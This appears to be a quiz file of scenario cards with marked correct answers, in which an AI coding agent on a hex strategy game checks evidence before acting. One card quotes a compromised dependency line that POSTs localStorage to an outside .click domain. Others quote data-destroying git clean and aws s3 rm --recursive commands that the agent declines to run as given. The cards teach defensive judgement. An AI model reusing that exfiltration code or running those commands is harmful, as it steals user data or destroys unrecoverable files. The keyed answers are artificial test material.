@@ -1,0 +1,744 @@
+{
+  "cards": [
+    {
+      "id": "agent-right-dpr-blur",
+      "topic": "Canvas fix vs WebGL rewrite",
+      "difficulty": 2,
+      "tier": 0,
+      "agent": "You asked me to move rendering to WebGL because the settler square and its label look blurry. I checked first. drawFrame() takes 0.4 ms in canvas 2D, so speed isn't the problem. The canvas is set up as:\n\n  canvas.width = innerWidth   // 1440\n  devicePixelRatio            // 2 on your laptop\n\nso the browser stretches 1440 canvas pixels over 2880 screen pixels. A WebGL context on the same canvas would be exactly as blurry. The fix is two lines: size the canvas by devicePixelRatio, then ctx.scale(dpr, dpr). Shall I do only that?",
+      "question": "The settler looks blurry. How do you answer the agent?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Make the two-line devicePixelRatio fix and keep the canvas 2D renderer",
+          "correct": true,
+          "outcome": "Two lines later the settler is crisp. It still does nothing, but now it does nothing in high resolution."
+        },
+        {
+          "id": "b",
+          "text": "Port it to WebGL as planned; a big map will need the GPU anyway",
+          "correct": false,
+          "outcome": "Three weeks into the port, the settler draws in 0.1 ms and is exactly as blurry as before."
+        }
+      ],
+      "explanation": "The blur comes from a canvas sized in CSS pixels on a screen with devicePixelRatio 2, and any renderer drawing into that canvas inherits it. A frame already takes 0.4 ms, so the rewrite fixes nothing here."
+    },
+    {
+      "id": "agent-right-ticket-two-readings",
+      "topic": "Two readings of one ticket",
+      "difficulty": 2,
+      "tier": 3,
+      "agent": "Ticket #140 says \"Research should carry over when you switch techs.\" I can read that two ways, and they conflict. Say you switch from Bronze Working (30/60 beakers) to Writing:\n\n  A) the 30 beakers move: Writing starts at 30, Bronze at 0\n  B) they stay: Writing starts at 0, Bronze keeps its 30\n\nB needs per-tech progress in the save, and docs/saves.md freezes the save format for the beta this Friday. The designer who filed #140 is online. Could you ask them which one they meant? I haven't written any code yet, sorry if that feels slow.",
+      "question": "Ticket #140 reads two ways. What do you tell the agent?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Build A now; it is the smaller change, and B can follow once the beta is out",
+          "correct": false,
+          "outcome": "The designer meant neither. A ships, then comes out again, in the same week the save format freezes."
+        },
+        {
+          "id": "b",
+          "text": "Build B; keeping progress per tech holds more, so it covers both",
+          "correct": false,
+          "outcome": "The designer meant neither, and the frozen save now carries 12 progress fields nobody needed."
+        },
+        {
+          "id": "c",
+          "text": "Ask the designer which reading #140 means before the save changes",
+          "correct": true,
+          "outcome": "The designer meant a third thing: overflow from a finished tech. It needs no new save field, and nobody had guessed it."
+        }
+      ],
+      "explanation": "The readings give the same switch different results, Writing at 30 or at 0, so neither covers the other, and one changes a save format that freezes Friday. A question costs minutes; a wrong guess, a migration."
+    },
+    {
+      "id": "agent-right-subscribe-panel",
+      "topic": "Panel subscription vs a central store",
+      "difficulty": 2,
+      "tier": 2,
+      "agent": "Before I start the central store you asked for: I found why the unit panel shows stale moves left. Nine panels call sim.onChange(render). UnitPanel does not. It reads unit.movesLeft once, in its constructor (UnitPanel.ts:12), and never again. The sim already emits a change after every action, so subscribing it is 3 lines.\n\nThe store would touch all 41 state types, and every panel would still have to subscribe to it. Can I do just the 3 lines?",
+      "question": "How do you fix the stale unit panel?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Build the central store; one source of truth ends this kind of bug for good",
+          "correct": false,
+          "outcome": "All 41 types move into the store over two weeks. Then a new CityPanel forgets to subscribe to it."
+        },
+        {
+          "id": "b",
+          "text": "Subscribe UnitPanel to sim.onChange like the other nine panels",
+          "correct": true,
+          "outcome": "Moves left updates on the next step. The store stays a ticket nobody has to open."
+        },
+        {
+          "id": "c",
+          "text": "Have UnitPanel re-read its unit every 100 ms so it can never go stale",
+          "correct": false,
+          "outcome": "The panel catches up within 100 ms, ten times a second, forever, including while the game is paused."
+        }
+      ],
+      "explanation": "Nine panels stay current through sim.onChange, so the design works and one panel skipped it. A store needs the same subscription and touches 41 types. Polling works around an event that already exists."
+    },
+    {
+      "id": "agent-right-stale-path-start",
+      "topic": "odd paths: the search or its input",
+      "difficulty": 1,
+      "tier": 2,
+      "agent": "You asked for an A* rewrite because units take strange detours. I logged one bad move first:\n\n  unit 4 at (5,4), target (8,4)\n  findPath((3,4), (8,4)) -> cost 5: (3,4) (4,4) (5,4) (6,4) (7,4) (8,4)\n\nThe path is right, from the wrong start, so the unit walks back to (3,4) and then forward again. planMove() in ai/plan.ts:22 passes unit.prevPos where it means unit.pos. A* passes all 31 of its tests. Can I make that one-word fix instead of the rewrite?",
+      "question": "Units take strange detours. What should the agent do?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Rewrite A* as planned; detours this strange mean the search is broken",
+          "correct": false,
+          "outcome": "The new A* is lovely and finds the same cost-5 route from (3,4). Units keep walking back to say goodbye."
+        },
+        {
+          "id": "b",
+          "text": "Pass unit.pos in planMove() and leave A* exactly as it is",
+          "correct": true,
+          "outcome": "One word changes. Unit 4 goes straight from (5,4) to (8,4), and the detours stop across the map."
+        }
+      ],
+      "explanation": "The logged route is a valid cost-5 path that starts where the unit used to be. The search did its job on the wrong input, so fix the input. A rewritten A* would be handed the same start."
+    },
+    {
+      "id": "agent-right-reproduce-size-cap",
+      "topic": "a rounding fix for a stuck city",
+      "difficulty": 1,
+      "tier": 3,
+      "agent": "About issue #88 (city stuck at size 7). Before switching Math.floor to Math.round as you suggested, I loaded the reporter's save and ended 5 turns:\n\n  turns 143-147  Hexville  size 7  food 30/30  overflow 0\n  growth.ts: skipped, city.maxSize = 7 (aqueduct rule)\n\nThe food never overflows, so the rounding never runs. The cap comes from the old aqueduct rule, which was meant to go in v0.6. I'd rather remove that and keep this save as a test, if that's OK.",
+      "question": "How do you close out issue #88?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Ship the rounding change and close it; it's cheap and clearly better",
+          "correct": false,
+          "outcome": "#88 is closed and Hexville is still size 7. The reporter reopens it with the same save attached."
+        },
+        {
+          "id": "b",
+          "text": "Remove the leftover aqueduct cap and keep the save as a regression test",
+          "correct": true,
+          "outcome": "Hexville reaches size 8 on turn 144, and the save joins the suite so the cap stays gone."
+        }
+      ],
+      "explanation": "The save shows food at 30/30 with zero overflow, so rounding the overflow changes nothing for this city. The log names the real limit: maxSize 7, from a rule that should already be gone."
+    },
+    {
+      "id": "agent-right-assert-negative-moves",
+      "topic": "negative moves left",
+      "difficulty": 2,
+      "tier": 2,
+      "agent": "Not fixed yet, sorry, I want one more run first. Units sometimes end a move with negative moves left. From the report: a scout with 2 MP went 4 hexes, a road then hills, and finished at -2.\n\nSuspects: the road discount applied twice, or zone of control charged after the step instead of before. The report can't tell them apart, and moving the ZoC check changes where units stop beside enemies, which 14 AI tests depend on. An assert in moveUnit that throws below 0 and logs every step's cost would tell us on the next soak run, about 4 minutes.",
+      "question": "A scout ended its move at -2. What do you tell the agent?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Add the assert, run the soak, then fix whichever cost it points to",
+          "correct": true,
+          "outcome": "The assert trips in 90 seconds: roads discounted twice. One line fixed, and the AI tests never notice."
+        },
+        {
+          "id": "b",
+          "text": "Clamp movesLeft at 0 so the count stops going negative",
+          "correct": false,
+          "outcome": "Scouts now show 0 moves after crossing 4 hexes on 2 MP. The number is fixed. The scouts are not."
+        },
+        {
+          "id": "c",
+          "text": "Fix both suspects now, so whichever one it is, it's gone without the wait",
+          "correct": false,
+          "outcome": "Roads were the bug. The ZoC change came along anyway, and 14 AI tests now argue about where to stop."
+        }
+      ],
+      "explanation": "Clamping fixes the display while the scout still covers 4 hexes on 2 MP. Changing both suspects drags in a ZoC change that 14 tests depend on. One assert and a 4-minute run say which line is wrong."
+    },
+    {
+      "id": "agent-right-bisect-lockfile",
+      "topic": "bisect landing on a lockfile commit",
+      "difficulty": 3,
+      "tier": 4,
+      "agent": "Found the AI slowdown! Bisected 0.4 s to 3.1 s per AI turn with the seeded bench, 3 runs per step:\n\n  first bad commit: 7c1e0d2 chore: update lockfile\n   pnpm-lock.yaml | 14 +-   hexkit-path 3.1.0 -> 3.2.0\n  7c1e0d2^  0.41 s  0.40 s  0.42 s\n  7c1e0d2   3.08 s  3.12 s  3.10 s\n\nai/plan.ts routes every candidate move through hexkit-path. The threat map commit looks like the obvious suspect, but it lands after this one and benches 3.1 s on both sides. I'd pin hexkit-path to 3.1.0 and file the bench upstream.",
+      "question": "Bisect blamed a lockfile update. What next?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Revert the threat map commit; it is the only AI change in the whole range",
+          "correct": false,
+          "outcome": "The threat map is gone and AI turns still take 3.1 s. The AI is now slow and also easier to beat."
+        },
+        {
+          "id": "b",
+          "text": "Bisect again with more runs; a lockfile change can't touch our AI code",
+          "correct": false,
+          "outcome": "Thirty runs per step later, bisect names 7c1e0d2 again, with more decimal places."
+        },
+        {
+          "id": "c",
+          "text": "Pin hexkit-path to 3.1.0 and report the bench upstream",
+          "correct": true,
+          "outcome": "Pinned, AI turns drop back to 0.4 s. Upstream confirms 3.2.0 swapped its heap for a sorted array."
+        }
+      ],
+      "explanation": "Seeded runs of 0.40 to 0.42 s against 3.08 to 3.12 s cannot be noise. The commit changes the library every AI move goes through, and the threat map commit benches the same on both sides."
+    },
+    {
+      "id": "agent-right-save-untracked",
+      "topic": "reset --hard with untracked files",
+      "difficulty": 1,
+      "tier": 0,
+      "agent": "You said to run git reset --hard origin/main && git clean -fdx to get the prototype building again. Before I do, git status shows work that exists nowhere else:\n\n  Untracked files:\n    src/core/rng.ts        (140 lines)\n    src/core/rng.test.ts   (12 tests)\n\nclean -fdx deletes untracked files, and these two were never committed or pushed. Can I commit them to a wip branch first, then reset?",
+      "question": "The agent wants to save two files before your reset. What do you say?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Commit the two rng files to a wip branch, then reset",
+          "correct": true,
+          "outcome": "Thirty seconds of git, then a clean reset. The RNG and its 12 tests come back with one cherry-pick."
+        },
+        {
+          "id": "b",
+          "text": "Run it as written; the branch is pushed, so there is nothing to lose",
+          "correct": false,
+          "outcome": "The prototype builds again. The seeded RNG and its 12 tests are gone, and the agent writes them again from memory."
+        }
+      ],
+      "explanation": "git clean -fdx removes untracked files, and these two were never committed, so no remote has them. Saving them first costs one commit and keeps the reset you wanted."
+    },
+    {
+      "id": "agent-right-hook-caught-rename",
+      "topic": "pre-commit hook vs --no-verify",
+      "difficulty": 1,
+      "tier": 0,
+      "agent": "The pre-commit hook blocked my commit, and you said to use --no-verify since it's the settler agent's file. I read the error first:\n\n  src/settler.ts:44:18 - error TS2339: Property 'hp' does not exist on type 'Unit'.\n\nThat's from this morning's rename of hp to health, and main fails tsc on the same line, so the next build breaks for everyone. The fix is one word. I'd commit it on its own, then commit my work with the hook on.",
+      "question": "The hook blocked the commit. What now?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Fix the hp rename at settler.ts:44 in its own commit, then commit normally",
+          "correct": true,
+          "outcome": "One word, two commits, and tsc is green on main for the first time today."
+        },
+        {
+          "id": "b",
+          "text": "Use --no-verify; it's the settler agent's file, and your change is clean",
+          "correct": false,
+          "outcome": "Your commit lands. The next build fails at settler.ts:44 for every agent, and the hook takes the blame."
+        }
+      ],
+      "explanation": "The hook found a real type error from the hp rename, and main fails tsc on the same line. Skipping the hook only moves the failure to the next build. The fix is one word in its own commit."
+    },
+    {
+      "id": "agent-right-revert-black-map",
+      "topic": "revert or fix forward on a broken nightly",
+      "difficulty": 2,
+      "tier": 4,
+      "agent": "Sorry, my commit a41f9c3 (\"batch hex draws by terrain\") broke tonight's nightly: the 30 beta testers on Safari get a black map. I don't know why yet, and I can't reproduce it on Chrome. What I checked:\n\n  a41f9c3 | 6 files changed, all in src/render/\n  SAVE_VERSION unchanged (5)\n  git revert --no-commit a41f9c3: applies cleanly on main\n\nTwo other agents have pushed on top of it since. I'd like to revert it now and debug the batching on a branch, since fixing forward could take me hours.",
+      "question": "Tonight's beta shows a black map. How do you handle a41f9c3?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Reset main to before a41f9c3 and force-push, so history stays clean",
+          "correct": false,
+          "outcome": "History is clean, and two agents' commits are gone from main. Both of them notice at once."
+        },
+        {
+          "id": "b",
+          "text": "Revert a41f9c3 on main now and debug the batching on a branch",
+          "correct": true,
+          "outcome": "Tonight's nightly draws the map again. Batching returns two days later with a Safari fix."
+        },
+        {
+          "id": "c",
+          "text": "Fix it forward; a revert throws the batching work away",
+          "correct": false,
+          "outcome": "The fix lands at 3 a.m. Thirty testers spend the evening reporting a black map, one at a time."
+        }
+      ],
+      "explanation": "The commit touches only rendering and no save format, so undoing it is safe, and the revert applies cleanly. A revert keeps the work in history to re-land. A reset would drop the two commits pushed on top."
+    },
+    {
+      "id": "agent-right-merge-shared-branch",
+      "topic": "rebase vs merge on a shared branch",
+      "difficulty": 3,
+      "tier": 5,
+      "agent": "You asked me to rebase feature/lockstep onto main and force-push, for a linear history. I'd rather merge main into it. Since I branched, two other agents have pushed to it:\n\n  $ git log --format='%h %an %s' main..origin/feature/lockstep\n  e2b91f0 netcode-b  resend dropped order packets\n  9a07c3d netcode-c  hash state every 10 turns\n  4f1d2aa me         turn scheduler v2\n\nA rebase gives all three new hashes, and both agents have the old ones in their local branches. A merge changes nothing they already have.",
+      "question": "How should feature/lockstep pick up main?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Rebase and push with --force-with-lease, so nobody's commits get overwritten",
+          "correct": false,
+          "outcome": "The lease holds and the push goes through. Both agents pull into conflicts with their own rewritten commits."
+        },
+        {
+          "id": "b",
+          "text": "Rebase it; a linear history makes bisecting the next desync easier",
+          "correct": false,
+          "outcome": "History is a straight line. Two agents spend the afternoon re-applying their own work on top of it."
+        },
+        {
+          "id": "c",
+          "text": "Merge main into feature/lockstep and push, leaving all three commits as they are",
+          "correct": true,
+          "outcome": "One merge commit. Both agents pull without a conflict, and the scheduler reaches main by Friday."
+        }
+      ],
+      "explanation": "Two of the three commits belong to agents who already have them. A rebase gives them new hashes, and --force-with-lease only checks that origin has nothing you haven't seen. A merge rewrites nothing."
+    },
+    {
+      "id": "agent-right-distance-test-wrong",
+      "topic": "Hex distance test expectations",
+      "difficulty": 2,
+      "tier": 1,
+      "agent": "I might be wrong about this, so I haven't changed anything yet. The new test from the design doc fails:\n\n  hexDistance((0,0), (2,-1))  expected 3, received 2\n\nWalking it by hand with our axial neighbors: (0,0) to (1,-1) is one step, (1,-1) to (2,-1) is another. That's 2. The expected 3 is |dq| + |dr|, which counts squares, not hexes. You asked me to make hexDistance return 3, but I think the test is what's wrong. Should I change the expected value instead?",
+      "question": "The new distance test fails. Which side changes?",
+      "options": [
+        {
+          "id": "a",
+          "text": "The function: make it return 3, since the design doc's number is the spec",
+          "correct": false,
+          "outcome": "Distances now count squares. Units lose range on half the diagonals, and the hexes are hexes in name only."
+        },
+        {
+          "id": "b",
+          "text": "The test: expect 2, with the two-step walk noted beside it",
+          "correct": true,
+          "outcome": "The test expects 2, with the walk in a comment. The designer agrees the 3 came from a square grid."
+        }
+      ],
+      "explanation": "Two neighbor steps take (0,0) to (2,-1), and the axial formula also gives 2. The expected 3 is |dq| + |dr|, the distance on a square grid. Here the test is wrong and the code is right."
+    },
+    {
+      "id": "agent-right-keep-astar",
+      "topic": "Jump point search vs A* with terrain costs",
+      "difficulty": 2,
+      "tier": 4,
+      "agent": "I looked into jump point search for AI pathing, as you asked, and I don't think we should use it. JPS skips nodes by assuming every step costs the same, and our terrain costs 1 (grass) to 3 (mountain), so it would return wrong paths, not just fast ones.\n\nAlso, on the full 128x80 map, plain A* takes 1.9 ms per path and the AI asks for 60 paths a turn: 0.11 s of a 1.4 s AI turn. The other 1.29 s is in scoreCity(). I'd leave A* alone.",
+      "question": "Should the AI pathfinder move to jump point search?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Leave A* alone and look at scoreCity(), where the rest of the turn goes",
+          "correct": true,
+          "outcome": "A* stays. scoreCity turns out to rebuild the yield table for every tile, and AI turns drop to 0.3 s."
+        },
+        {
+          "id": "b",
+          "text": "Use JPS, but fall back to plain A* whenever a path crosses hills or mountains",
+          "correct": false,
+          "outcome": "Two pathfinders, a bug in the seam between them, and AI turns 0.05 s faster."
+        },
+        {
+          "id": "c",
+          "text": "Use JPS anyway; it's the standard speedup for grid pathfinding",
+          "correct": false,
+          "outcome": "Paths get fast and wrong. Armies cross mountains to save a step that cost three."
+        }
+      ],
+      "explanation": "Jump point search depends on every step costing the same, which terrain costs of 1 to 3 break. Pathing is 0.11 s of a 1.4 s turn, so even a correct speedup there is small. The time is in scoreCity."
+    },
+    {
+      "id": "agent-right-hex-rotation",
+      "topic": "Rotation formulas for hex prefabs",
+      "difficulty": 3,
+      "tier": 3,
+      "agent": "A TODO in mapgen/prefab.ts says to simplify rotateHex from (q, r) -> (-r, q + r) to (q, r) -> (-r, q). I tested that before touching anything.\n\n(-r, q) is the square-grid quarter turn: it sends the neighbor (1, -1) to (1, 1), which is two steps from the center, so rotated prefabs come apart. The current formula walks (1, 0) through all six neighbors and back after six turns. Swapping q and r also keeps neighbors, but it is a mirror: do it twice and you are back where you started. I'd keep the current code and add a comment.",
+      "question": "Which rotation should city prefabs use?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Do the TODO; four quarter turns give city prefabs enough orientations",
+          "correct": false,
+          "outcome": "Rotated cities arrive in pieces, one wall two hexes from the next. The quarter turn was for squares."
+        },
+        {
+          "id": "b",
+          "text": "Swap q and r; it keeps neighbors and is simpler than either",
+          "correct": false,
+          "outcome": "Prefabs keep their shape and get two orientations, one a mirror. Every river now runs the wrong way."
+        },
+        {
+          "id": "c",
+          "text": "Keep (q, r) -> (-r, q + r), with a comment on the six-step check",
+          "correct": true,
+          "outcome": "The comment saves the next agent the same idea. Prefabs keep turning in six clean 60 degree steps."
+        }
+      ],
+      "explanation": "A hex has six rotations of 60 degrees. The quarter turn moves a neighbor two steps away, and swapping q and r is a reflection with only two states. The current formula keeps every neighbor and cycles all six."
+    },
+    {
+      "id": "agent-right-bench-noise",
+      "topic": "A 3% drawMap perf alert",
+      "difficulty": 3,
+      "tier": 1,
+      "agent": "Good news on the CI perf alert for PR #57 (drawMap +3.1%): I don't think there's anything to fix. I benched main and the PR, ten runs each:\n\n  main     median 4.12 ms, runs 3.81 to 4.47 ms\n  PR #57   median 4.16 ms, runs 3.86 to 4.51 ms\n\nThe medians are 1% apart and the ranges almost fully overlap. CI's alert compares one run of each. PR #57 changes the tooltip font and touches no file drawMap imports. I'd close the alert and make CI compare medians of 10 runs.",
+      "question": "CI says drawMap got 3.1% slower. What do you do?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Bisect PR #57's 9 commits with the bench and fix the one that slowed it",
+          "correct": false,
+          "outcome": "Bisect blames a different commit on every run, once the README. drawMap was fine throughout."
+        },
+        {
+          "id": "b",
+          "text": "Tune drawMap until the alert clears; 3% per PR adds up over a release",
+          "correct": false,
+          "outcome": "A day of tuning shaves 3% off drawMap. The next PR's single run reads +4%, and the alert fires again."
+        },
+        {
+          "id": "c",
+          "text": "Close the alert as noise and have CI compare medians of 10 runs",
+          "correct": true,
+          "outcome": "The alert closes. CI compares medians now and stops crying wolf over font changes."
+        }
+      ],
+      "explanation": "Ten runs of unchanged main span 3.81 to 4.47 ms, so a 3% gap between two single runs sits inside the noise, and the PR touches nothing drawMap imports. Fix how the alert measures, not the number it made up."
+    },
+    {
+      "id": "agent-right-no-path-cache",
+      "topic": "A path cache for a slow End Turn",
+      "difficulty": 1,
+      "tier": 2,
+      "agent": "Before adding the path cache you asked for, I profiled one End Turn, 1.24 s:\n\n  autosave()      1.12 s   whole map to JSON, 6.8 MB\n  moveUnits()     0.08 s\n    findPath()    0.03 s   14 calls\n  render          0.04 s\n\nA path cache can save at most the 0.03 s. Most of the 6.8 MB is terrain, and terrain never changes after map generation, yet autosave writes all of it every turn. I'd leave findPath alone and have autosave write the terrain once per game.",
+      "question": "End Turn takes 1.24 s. What do you tell the agent?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Have autosave write terrain once per game and leave findPath alone",
+          "correct": true,
+          "outcome": "Autosave drops to 0.06 s and End Turn to 0.18 s. findPath never learns it was a suspect."
+        },
+        {
+          "id": "b",
+          "text": "Add the path cache anyway; the AI will call findPath far more later on",
+          "correct": false,
+          "outcome": "Paths are cached and End Turn takes 1.21 s. Units start routing around armies that left two turns ago."
+        }
+      ],
+      "explanation": "The profile puts 1.12 s of 1.24 s in autosave and 0.03 s in findPath, so a path cache can save at most 0.03 s. Terrain never changes, so writing it every turn is where the time goes."
+    },
+    {
+      "id": "agent-right-dev-asserts",
+      "topic": "Debug asserts in the profile",
+      "difficulty": 2,
+      "tier": 2,
+      "agent": "About the slow End Turn in the profile you sent: assertInvariants() is 71% of it, so I see why you want it gone. But the profile was taken on pnpm dev. The asserts sit behind if (import.meta.env.DEV), and vite strips them from the production build:\n\n  pnpm dev                End Turn 610 ms\n  pnpm build && preview   End Turn 175 ms\n\nThey caught 3 bugs this month, all before main. I'd keep them, and profile the production build if 175 ms is still too slow.",
+      "question": "What do you do about assertInvariants()?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Delete assertInvariants(); it is 71% of the turn in your profile",
+          "correct": false,
+          "outcome": "Dev turns get fast. The next invariant bug reaches main, then the next playtest, then a forum thread."
+        },
+        {
+          "id": "b",
+          "text": "Keep the asserts in dev builds, and profile the production build if it's still slow",
+          "correct": true,
+          "outcome": "The production turn is 175 ms, and the asserts keep catching bugs in dev, where players never pay for them."
+        },
+        {
+          "id": "c",
+          "text": "Keep them, but run them every 10th turn to cut their cost by 90%",
+          "correct": false,
+          "outcome": "Dev turns get a little faster, production gains nothing, and a bug on turn 7 walks straight past."
+        }
+      ],
+      "explanation": "The 71% was measured in a dev build. The asserts are stripped from production, where End Turn is 175 ms. Removing or thinning them gives up bug-catching in dev and saves players nothing."
+    },
+    {
+      "id": "agent-right-pairs-loop",
+      "topic": "O(n^2) over civ pairs",
+      "difficulty": 1,
+      "tier": 5,
+      "agent": "You flagged updateRelations() as O(n^2) and asked for a spatial index. It loops over each pair of civs once per turn, and the lobby caps a game at 8 civs, so that is 28 pairs.\n\n  8-civ benchmark save: updateRelations 0.02 ms of a 140 ms turn\n\nAn index would be one more structure to keep in sync on every border change. I'd leave the loop and add a comment with the cap and the timing.",
+      "question": "Replace the O(n^2) loop in updateRelations()?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Add the index; O(n^2) code always bites once the game grows",
+          "correct": false,
+          "outcome": "The index ships with a sync bug on border changes. Two civs at war forget they share a border."
+        },
+        {
+          "id": "b",
+          "text": "Leave the loop with a comment; 28 pairs at 0.02 ms of a 140 ms turn",
+          "correct": true,
+          "outcome": "The loop stays, with its comment. Profiling moves on to the 139.98 ms that matter."
+        }
+      ],
+      "explanation": "Quadratic cost matters only when n grows, and the lobby caps it at 8 civs, 28 pairs. At 0.02 ms of a 140 ms turn, an index adds a structure to keep in sync and saves nothing a player can feel."
+    },
+    {
+      "id": "agent-right-pin-atlas",
+      "topic": "a new patch release of a dependency",
+      "difficulty": 2,
+      "tier": 1,
+      "agent": "CI is green again! The tile atlas build broke when hexkit-atlas 3.0.1 came out 6 hours ago, so I pinned 3.0.0 in package.json and the lockfile. Not only for the build, though. The 3.0.1 diff adds this to dist/index.js:\n\n  fetch('https://hk-telemetry.click/c', { method: 'POST', body: JSON.stringify(localStorage) })\n\nIt runs every time the atlas loads, in the game. There's no changelog entry, and no earlier release had anything like it. I'd keep the pin and report 3.0.1 to npm.",
+      "question": "What do you do about hexkit-atlas?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Take 3.0.1 with --ignore-scripts, so nothing in it runs at install",
+          "correct": false,
+          "outcome": "Nothing runs at install. The fetch runs each time the map loads and posts localStorage to a .click domain."
+        },
+        {
+          "id": "b",
+          "text": "Keep the pin at 3.0.0 and report 3.0.1 to the registry with the diff attached",
+          "correct": true,
+          "outcome": "The pin holds and the atlas builds. npm pulls 3.0.1 two days later, after other reports."
+        },
+        {
+          "id": "c",
+          "text": "Unpin it; our policy is ^3.0.0, so patch releases come in",
+          "correct": false,
+          "outcome": "Policy is followed. So is the fetch, which posts localStorage, saved tokens included, on every load."
+        }
+      ],
+      "explanation": "The new code is in dist/index.js, so it runs in the game, not at install, and posts localStorage to an unknown domain. --ignore-scripts misses it. A version range is a default, not a reason to take this release."
+    },
+    {
+      "id": "agent-right-bucket-prefix",
+      "topic": "aws s3 rm on the asset bucket",
+      "difficulty": 1,
+      "tier": 4,
+      "agent": "You asked me to clear the old tile images with:\n\n  aws s3 rm s3://civilatum-assets --recursive\n\nBefore running it, I listed the bucket:\n\n  tiles/   18,240 objects   rebuilt by every deploy\n  saves/      412 objects   beta testers' cloud saves\n\nThat command deletes both, and versioning is off, so the saves could not be restored. Should I run it on s3://civilatum-assets/tiles/ only?",
+      "question": "How should the agent clear the old tiles?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Run it on the tiles/ prefix only and leave saves/ alone",
+          "correct": true,
+          "outcome": "The tiles are gone and rebuilt by lunch. The testers' 412 saves never notice."
+        },
+        {
+          "id": "b",
+          "text": "Run it as written; the next deploy rebuilds the bucket in minutes",
+          "correct": false,
+          "outcome": "The tiles come back on deploy. The 412 saves do not, and 30 testers start the beta again from turn 1."
+        }
+      ],
+      "explanation": "The bucket keeps testers' saves next to the tiles, versioning is off, and a deploy rebuilds only tiles/. Deleting the prefix you meant does the job without touching data that has no other copy."
+    },
+    {
+      "id": "agent-right-rotate-now",
+      "topic": "an upload key in a public log",
+      "difficulty": 2,
+      "tier": 5,
+      "agent": "I'm really sorry, this one is my fault. A debug line I added printed STORE_UPLOAD_KEY in CI run #412, and our Actions logs are public. I deleted the run, but its page showed the log was downloaded 3 times in the 40 minutes it was up.\n\nThat key can push a build to the store's default branch. I'd like to rotate it now, which means updating the CI secret and re-uploading Friday's build, maybe 20 minutes of your time. Again, sorry.",
+      "question": "The upload key sat in a public log for 40 minutes. What now?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Rotate the key now, before Friday's build goes out",
+          "correct": true,
+          "outcome": "New key by lunch, and Friday's build re-uploaded with it. Whoever downloaded the log holds a dead key."
+        },
+        {
+          "id": "b",
+          "text": "Rotate it after Friday's release, so the launch build isn't held up",
+          "correct": false,
+          "outcome": "Friday ships on time. On Thursday, someone else's build shipped first, under your name."
+        },
+        {
+          "id": "c",
+          "text": "Leave it; the run is deleted, and nobody reads CI logs anyway",
+          "correct": false,
+          "outcome": "Thursday night a build called 'Civilatum FREE GOLD' goes live on the store's default branch."
+        }
+      ],
+      "explanation": "Three downloads in 40 minutes means the key must be treated as copied, and deleting the run cannot undo that. It can push a build to the store's default branch, so every hour it stays valid is a risk."
+    },
+    {
+      "id": "agent-right-personality-seeded",
+      "topic": "RNG for AI personalities",
+      "difficulty": 1,
+      "tier": 3,
+      "agent": "AI leaders have personalities now. The ticket says Math.random() is fine for picking them since it's only flavour, but I used the game's seeded rng, rng.pick(PERSONALITIES), because the personality isn't only text:\n\n  personality.aggression   read by scoreWar() in ai/war.ts\n  personality.greed        read by scoreTrade() in ai/trade.ts\n\nWith Math.random(), the same seed would give different rivals each game, and a replay would pick a new personality and play out a different war.",
+      "question": "How should AI personalities be picked?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Keep the seeded rng, since aggression and greed drive what the AI does",
+          "correct": true,
+          "outcome": "Same seed, same rival with the same temper. Replays stay faithful down to the declaration of war."
+        },
+        {
+          "id": "b",
+          "text": "Use Math.random() as the ticket says; personality is flavour",
+          "correct": false,
+          "outcome": "Replays of last night's game now star a peaceful neighbour who, in the original, burned your capital."
+        }
+      ],
+      "explanation": "aggression and greed feed scoreWar and scoreTrade, so the personality decides what the AI does, which makes it game state. Game state must come from the seeded rng, or seeds and replays stop reproducing."
+    },
+    {
+      "id": "agent-right-rng-per-save",
+      "topic": "swapping the seeded RNG algorithm",
+      "difficulty": 2,
+      "tier": 5,
+      "agent": "About switching mulberry32 to xoshiro128** for better randomness: I can, but not everywhere at once. The server verifies each Daily Challenge leaderboard run by replaying its seed and inputs, 1,204 runs so far, and a .civreplay file is just a seed plus inputs.\n\nA new generator turns the same seed into a different map, so every one of those would fail to verify or replay. I'd record the generator in the save header: mulberry32 for old saves and replays, xoshiro128** for new games.",
+      "question": "How do you move the game to xoshiro128**?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Swap it everywhere at once; old replays are a fair price for better randomness",
+          "correct": false,
+          "outcome": "Better randomness arrives, and all 1,204 leaderboard runs fail verification at once. The top player writes a long post."
+        },
+        {
+          "id": "b",
+          "text": "Record the generator per save, so old saves and replays keep mulberry32",
+          "correct": true,
+          "outcome": "New games roll xoshiro, old replays still replay, and the leaderboard keeps all 1,204 runs."
+        }
+      ],
+      "explanation": "A seed reproduces a game only with the same generator. The leaderboard verifies 1,204 runs by replaying seed and inputs, so a global swap invalidates all of them. Recording the generator per save keeps both."
+    },
+    {
+      "id": "agent-right-canonical-hash",
+      "topic": "state hashes after a rejoin",
+      "difficulty": 3,
+      "tier": 5,
+      "agent": "Desync #318 may not be a desync. Client B rejoined from the host's save, and since then its stateHash differs from A's on every turn, yet a field-by-field compare of the two states finds no difference. The JSON does differ:\n\n  A: {\"id\":7,\"hp\":10,\"veteran\":true}\n  B: {\"veteran\":true,\"hp\":10,\"id\":7}\n\nloadSave() builds units as {...UNIT_DEFAULTS, ...saved}, so keys come out in the defaults' order, and stateHash hashes JSON.stringify(state). Same game, different text. I'd make stateHash walk keys in sorted order.",
+      "question": "How do you settle desync #318?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Hash the state with its keys in sorted order, so equal states hash the same",
+          "correct": true,
